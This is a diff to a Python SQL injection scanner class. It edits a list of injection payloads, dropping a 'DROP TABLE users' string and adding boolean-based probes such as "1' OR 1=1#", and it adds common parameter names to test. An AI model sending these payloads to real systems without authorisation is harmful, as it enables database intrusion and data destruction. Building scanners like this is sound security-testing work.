@@ -19,14 +19,26 @@ class SQLInjectionScan:
         "fatal error",
         "syntax error at or near"
     ]
-
+    
     SQL_PAYLOADS = [
         "' OR 1=1 --",
         '" OR 1=1 --',
         "' OR 'a'='a'",
         '" OR "a"="a"',
-        "'; DROP TABLE users; --",
-        "' UNION SELECT NULL, version(); --"
+        "' UNION SELECT NULL, version(); --",
+        "'1' OR 1=1#",
+        "1' OR 1=1#",
+        "1' AND 1=2#"
+    ]
+    
+    SHORT_PARAMETER_LIST = [
+        "id",
+        "user",
+        "email",
+        "search",
+        "q",
+        "page",
+        "category"
     ]
 
     ADVANCED_SQL_PAYLOADS = [
@@ -66,3 +78,5 @@ class SQLInjectionScan:
         if "error" in response.lower():
             return "Possible SQL Injection Error Detected"
         return "Response processed successfully"
+    
+    
